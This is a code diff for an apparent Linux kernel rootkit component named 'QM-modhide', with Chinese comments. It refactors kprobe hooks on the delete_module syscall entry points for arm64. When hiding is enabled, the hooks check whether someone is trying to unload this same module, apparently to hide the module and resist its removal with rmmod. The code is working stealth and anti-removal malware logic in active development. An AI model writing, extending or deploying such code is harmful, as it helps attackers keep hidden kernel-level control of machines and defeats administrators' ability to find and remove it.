@@ -71,17 +71,14 @@ int QM_modhide_list_hidden(void)
 static struct kprobe g_rmmod_kp;
 static bool g_rmmod_kp_on;
 
-static int modhide_rmmod_pre(struct kprobe *p, struct pt_regs *regs)
+static int modhide_rmmod_check(const char __user *uname)
 {
 	/* 模块名最长 64 字节（MODULE_NAME_LEN 在不同版本里有不同定义，这里用字面量） */
 	char name[64];
-	const char __user *uname;
 	bool matched = false;
 
-	(void)p;
 	if (!READ_ONCE(g_list_hidden))
 		return 0;
-	uname = (const char __user *)regs->regs[0];
 	memset(name, 0, sizeof(name));
 	if (!(uname && __copy_from_user_inatomic(name, uname, sizeof(name) - 1))) {
 		if (name[0] && !strncmp(name, THIS_MODULE->name, sizeof(name) - 1))
@@ -97,11 +94,32 @@ static int modhide_rmmod_pre(struct kprobe *p, struct pt_regs *regs)
 	return 0;
 }
 
-static const char *const g_rmmod_syms[] = {
-	"__arm64_sys_delete_module.cfi_jt",
-	"__arm64_sys_delete_module",
-	"__se_sys_delete_module",
-	"sys_delete_module",
+/* 系统调用 wrapper：regs[0] 是 pt_regs 指针，名字在 pt_regs->regs[0] */
+static int modhide_rmmod_pre_ptregs(struct kprobe *p, struct pt_regs *regs)
+{
+	struct pt_regs *uregs = (struct pt_regs *)regs->regs[0];
+
+	(void)p;
+	if (!uregs || !modhide_kptr(uregs))
+		return 0;
+	return modhide_rmmod_check((const char __user *)uregs->regs[0]);
+}
+
+/* 内核内部实现：regs[0] 直接就是 module name 用户指针 */
+static int modhide_rmmod_pre_direct(struct kprobe *p, struct pt_regs *regs)
+{
+	(void)p;
+	return modhide_rmmod_check((const char __user *)regs->regs[0]);
+}
+
+static const struct {
+	const char *name;
+	int (*pre)(struct kprobe *, struct pt_regs *);
+} g_rmmod_syms[] = {
+	{ "__arm64_sys_delete_module.cfi_jt", modhide_rmmod_pre_ptregs },
+	{ "__arm64_sys_delete_module", modhide_rmmod_pre_ptregs },
+	{ "__se_sys_delete_module", modhide_rmmod_pre_direct },
+	{ "sys_delete_module", modhide_rmmod_pre_direct },
 };
 
 static void modhide_rmmod_watch(void)
@@ -110,13 +128,14 @@ static void modhide_rmmod_watch(void)
 
 	if (g_rmmod_kp_on)
 		return;
-	for (i = 0; i < ARRAY_SIZE(g_rmmod_syms); i++) {
+	for (i = 0; i < (int)ARRAY_SIZE(g_rmmod_syms); i++) {
 		memset(&g_rmmod_kp, 0, sizeof(g_rmmod_kp));
-		g_rmmod_kp.symbol_name = g_rmmod_syms[i];
-		g_rmmod_kp.pre_handler = modhide_rmmod_pre;
+		g_rmmod_kp.symbol_name = g_rmmod_syms[i].name;
+		g_rmmod_kp.pre_handler = g_rmmod_syms[i].pre;
 		if (register_kprobe(&g_rmmod_kp) == 0) {
 			g_rmmod_kp_on = true;
-			pr_info("[QM-modhide] rmmod 兜底已挂: %s\n", g_rmmod_syms[i]);
+			pr_info("[QM-modhide] rmmod 兜底已挂: %s\n",
+				g_rmmod_syms[i].name);
 			return;
 		}
 	}
